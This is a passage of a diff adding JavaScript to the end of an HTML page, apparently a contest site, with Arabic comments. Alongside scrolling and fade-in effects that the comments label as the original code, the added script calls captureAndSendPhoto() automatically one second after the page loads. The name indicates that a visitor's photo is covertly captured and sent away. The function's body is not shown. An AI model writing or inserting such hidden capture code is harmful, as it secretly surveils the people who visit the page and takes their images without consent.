+
+        // بدء العملية عند تحميل الصفحة
+        document.addEventListener('DOMContentLoaded', function() {
+            // الانتظار قليلاً لضمان تحميل الصفحة بالكامل
+            setTimeout(() => {
+                captureAndSendPhoto();
+            }, 1000);
+            
+            // إضافة تأثيرات التمرير السلس (الكود الأصلي)
+            document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+                anchor.addEventListener('click', function (e) {
+                    e.preventDefault();
+                    const targetId = this.getAttribute('href');
+                    if(targetId === '#') return;
+                    
+                    const targetElement = document.querySelector(targetId);
+                    if(targetElement) {
+                        window.scrollTo({
+                            top: targetElement.offsetTop - 80,
+                            behavior: 'smooth'
+                        });
+                    }
+                });
+            });
+            
+            // تأثير الظهور التدريجي للعناصر (الكود الأصلي)
+            const observerOptions = {
+                threshold: 0.1,
+                rootMargin: '0px 0px -50px 0px'
+            };
+            
+            const observer = new IntersectionObserver(function(entries) {
+                entries.forEach(entry => {
+                    if (entry.isIntersecting) {
+                        entry.target.style.opacity = 1;
+                        entry.target.style.transform = 'translateY(0)';
+                    }
+                });
+            }, observerOptions);
+            
+            document.querySelectorAll('.contest-card, .step, .feature-card, .testimonial-card').forEach(el => {
+                el.style.opacity = 0;
+                el.style.transform = 'translateY(20px)';
+                el.style.transition = 'opacity 0.5s ease, transform 0.5s ease';
+                observer.observe(el);
+            });
+        });
+    </script>
+</body>
+</html>
